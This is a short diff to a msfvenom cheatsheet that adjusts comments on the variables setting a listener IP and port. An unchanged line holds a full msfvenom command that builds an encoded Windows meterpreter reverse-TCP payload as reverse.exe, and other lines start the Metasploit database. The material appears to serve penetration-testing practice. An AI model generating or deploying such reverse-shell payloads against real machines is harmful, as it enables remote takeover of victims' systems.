@@ -2,8 +2,8 @@
      msfdb init
      msfdb start
 # msfvenom Cheatsheet.md
-      export lhost=1.1.1.1 // our local ip
-      export lport=4446 // use a different port!
+      export lhost=1.1.1.1 ;// our local ip
+      export lport=4446 ;// use a different port!
       msfvenom -p windows/meterpreter/reverse_tcp LHOST=$lhost LPORT=$lport -e x86/shikata_ga_nai -f exe -o reverse.exe
 
 ## Examples
